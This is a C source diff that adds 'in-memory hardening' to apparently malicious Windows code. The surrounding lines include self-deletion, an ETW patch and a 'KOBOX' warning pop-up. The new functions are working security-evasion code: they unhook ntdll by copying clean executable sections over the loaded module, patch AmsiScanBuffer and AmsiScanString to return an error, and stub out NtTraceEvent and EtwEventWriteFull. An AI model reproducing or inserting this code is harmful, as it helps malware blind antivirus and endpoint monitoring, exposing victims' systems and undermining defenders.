@@ -342,7 +342,10 @@ void _strip_zone() {
     DeleteFileW(self);
 }
 
+void _harden();
+
 void _patch_etw() {
+    _harden();
     HMODULE n = GetModuleHandleW(L"ntdll.dll");
     if (!n) return;
     BYTE* p = (BYTE*)GetProcAddress(n, "EtwEventWrite");
@@ -388,5 +391,66 @@ void _announce(const char* text, const WCHAR* name) {
         if (MultiByteToWideChar(CP_UTF8, 0, text, -1, w, 8192))
             MessageBoxW(0, w, L"KOBOX", MB_ICONWARNING | MB_TOPMOST | MB_SETFOREGROUND);
         _hfree(w);
+    }
+}
+
+// ---- in-memory hardening ----
+
+static void _patch_bytes(void* a, const BYTE* b, SIZE_T n) {
+    if (!a) return;
+    DWORD o;
+    if (VirtualProtect(a, n, PAGE_EXECUTE_READWRITE, &o)) {
+        CopyMemory(a, b, n);
+        VirtualProtect(a, n, o, &o);
+    }
+}
+
+void _unhook_ntdll() {
+    WCHAR sys[MAX_PATH];
+    if (!GetSystemDirectoryW(sys, MAX_PATH)) return;
+    lstrcatW(sys, L"\\ntdll.dll");
+    HANDLE hf = CreateFileW(sys, GENERIC_READ, FILE_SHARE_READ, 0, OPEN_EXISTING, 0, 0);
+    if (hf == INVALID_HANDLE_VALUE) return;
+    HANDLE hm = CreateFileMappingW(hf, 0, PAGE_READONLY | SEC_IMAGE, 0, 0, 0);
+    if (!hm) { CloseHandle(hf); return; }
+    BYTE* clean = (BYTE*)MapViewOfFile(hm, FILE_MAP_READ, 0, 0, 0);
+    if (!clean) { CloseHandle(hm); CloseHandle(hf); return; }
+    BYTE* live = (BYTE*)GetModuleHandleW(L"ntdll.dll");
+    if (live) {
+        IMAGE_DOS_HEADER* dos = (IMAGE_DOS_HEADER*)clean;
+        IMAGE_NT_HEADERS* nt = (IMAGE_NT_HEADERS*)(clean + dos->e_lfanew);
+        IMAGE_SECTION_HEADER* s = IMAGE_FIRST_SECTION(nt);
+        for (WORD i = 0; i < nt->FileHeader.NumberOfSections; i++, s++) {
+            if (s->Characteristics & IMAGE_SCN_MEM_EXECUTE) {
+                DWORD o;
+                BYTE* dst = live + s->VirtualAddress;
+                if (VirtualProtect(dst, s->Misc.VirtualSize, PAGE_EXECUTE_READWRITE, &o)) {
+                    CopyMemory(dst, clean + s->VirtualAddress, s->Misc.VirtualSize);
+                    VirtualProtect(dst, s->Misc.VirtualSize, o, &o);
+                }
+            }
+        }
+    }
+    UnmapViewOfFile(clean);
+    CloseHandle(hm);
+    CloseHandle(hf);
+}
+
+void _patch_amsi() {
+    HMODULE a = LoadLibraryW(L"amsi.dll");
+    if (!a) return;
+    const BYTE b[] = { 0xB8, 0x57, 0x00, 0x07, 0x80, 0xC3 };
+    _patch_bytes((void*)GetProcAddress(a, "AmsiScanBuffer"), b, 6);
+    _patch_bytes((void*)GetProcAddress(a, "AmsiScanString"), b, 6);
+}
+
+void _harden() {
+    _unhook_ntdll();
+    _patch_amsi();
+    HMODULE n = GetModuleHandleW(L"ntdll.dll");
+    if (n) {
+        const BYTE z[] = { 0x31, 0xC0, 0xC3 };
+        _patch_bytes((void*)GetProcAddress(n, "NtTraceEvent"), z, 3);
+        _patch_bytes((void*)GetProcAddress(n, "EtwEventWriteFull"), z, 3);
     }
 }
